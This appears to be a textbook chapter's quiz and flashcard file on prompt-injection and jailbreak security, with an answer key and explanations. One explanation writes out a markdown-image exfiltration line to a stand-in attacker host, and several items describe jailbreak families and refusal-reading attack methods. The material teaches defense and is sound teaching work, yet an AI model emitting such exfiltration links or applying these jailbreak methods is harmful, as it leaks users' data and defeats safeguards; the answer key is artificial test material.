@@ -1,0 +1,57 @@
+# Self-check for chapter 13.12. `answer` is the 0-based index of the right choice.
+quiz:
+  - q: "A user asks your assistant to summarize a web page. The page contains hidden text telling the assistant to email the user's files to an attacker. What is this?"
+    choices: ["A jailbreak", "Indirect prompt injection", "Direct prompt injection", "Data poisoning of the training set"]
+    answer: 1
+    why: "The attacker never talks to the model; the instruction arrives inside content the application retrieved. That is indirect injection (Greshake et al. 2023)."
+  - q: "Why can't prompt injection be fixed the way SQL injection was, by escaping input?"
+    choices: ["LLMs are too slow for escaping", "Escaped text is still read as instructions", "Instructions and data share one channel", "Attackers bypass escaping with HTTPS"]
+    answer: 2
+    why: "Parameterized queries keep SQL code and data apart. An LLM reads instructions and data in one token stream with no separate channel for commands, so any text can act as an instruction and escaping quotes or angle brackets changes nothing."
+  - q: "Your injection classifier detects 99% of attacks in your test set. What should you conclude about deploying an email agent that can send mail?"
+    choices: ["It is safe to deploy", "Raise the threshold until it detects 100%", "Remove the system prompt", "It is not enough: limit side-effect tools"]
+    answer: 3
+    why: "A probabilistic filter against an adaptive attacker eventually fails: attackers can retry and rephrase until they hit the 1%. Capability limits or approval for side-effect tools bound what a successful injection can do."
+  - q: "A new guardrail blocks every request that contains the word 'ignore'. Which metric reveals what is wrong with it?"
+    choices: ["False refusal rate", "Violation rate", "Latency", "Token count"]
+    answer: 0
+    why: "Blocking benign requests such as 'ignore my typo' shows up as false refusals. Always report it next to the violation rate."
+  - q: "Why is a markdown image in model output a data-exfiltration risk?"
+    choices: ["Images can contain viruses", "Images are large and slow to load", "Rendering it fetches the URL", "Markdown is not valid JSON"]
+    answer: 2
+    why: "An injected instruction can make the model emit ![](https://attacker/?d=secret). Many interfaces fetch the image URL automatically on render, sending any data in the URL to its host with no click. Allowlist link hosts."
+  - q: "Which change breaks the 'lethal trifecta' for an assistant that reads the web and has access to the user's inbox?"
+    choices: ["A stricter system prompt forbidding page instructions", "Escaping quotes and angle brackets in retrieved text", "Lowering the temperature", "Human approval for outgoing messages after web reads"]
+    answer: 3
+    why: "The trifecta is private data, untrusted content and external communication. Gating outbound communication after untrusted input breaks the data-theft path; prompt wording and escaping do not remove any leg."
+  - q: "What does putting a random canary string in your system prompt let you do?"
+    choices: ["Encrypt the prompt at rest", "Detect that the prompt leaked", "Prevent every injection attempt", "Speed up prompt caching"]
+    answer: 1
+    why: "If the canary ever appears in an output, the prompt is leaking and the reply can be blocked. It detects; it does not prevent."
+  - q: "An automated attacker that reads the refusal text breaks the assistant in about 10 queries; random sampling needs about 50. What does the first attacker exploit?"
+    choices: ["The refusal says why it refused, so each message tells the attacker which part of the prompt to change", "The refusals are random", "The model has no filter at all", "The model cannot count"]
+    answer: 0
+    why: "A refusal such as 'this asks me to send data out' names the component that triggered it. Explanatory refusals are a feedback signal for the attacker, which is also why attack success is reported against a query budget."
+  - q: "Every jailbreak in the toy fooled the model, yet no email was sent when the capability policy was in place. Why?"
+    choices: ["The jailbreaks were detected by the filter first", "The policy checks what the action would do (untrusted context, recipient off the allowlist, no approval), not how the attack was phrased", "The model refused after all", "Emails are always blocked in an inbox assistant"]
+    answer: 1
+    why: "The policy limits capabilities instead of recognising attacks, so a cleverer phrasing does not change its decision. It is the layer that bounds the damage when the model-level defenses fail."
+cards:
+  - front: "Prompt injection (definition)"
+    back: "Untrusted input that the model treats as instructions, overriding the application developer's intent."
+  - front: "Direct vs. indirect prompt injection"
+    back: "Direct: the user types the attack. Indirect: the attack is planted in content the app retrieves (web, email, documents, tool output)."
+  - front: "Violation rate and false refusal rate"
+    back: "Violation rate: successful attacks / attempts. False refusal rate: safe requests refused / safe requests."
+  - front: "PII masking with a reverse map"
+    back: "Replace PII with placeholders before the model call, keep placeholder -> value locally, restore in the answer."
+  - front: "Luhn checksum"
+    back: "From the right, double every second digit, subtract 9 if over 9, sum all digits; valid if the sum is a multiple of 10."
+  - front: "Spotlighting (Hines et al. 2024)"
+    back: "Mark untrusted text (delimiters, datamarking with a marker between words, or base64 encoding) and tell the model marked text is data."
+  - front: "The lethal trifecta (Willison 2025)"
+    back: "Private data + untrusted content + external communication. Remove any one to block data theft by injection."
+  - front: "Instruction hierarchy (Wallace et al. 2024)"
+    back: "Train the model to give priority to system over user over tool-output instructions."
+  - front: "Jailbreak families"
+    back: "Obfuscation (leetspeak, base64, other languages), format and framing (JSON, hypothetical, claimed authority), role-play (a persona without limits). Automated: GCG-style suffix search, PAIR-style attacker reading refusals."
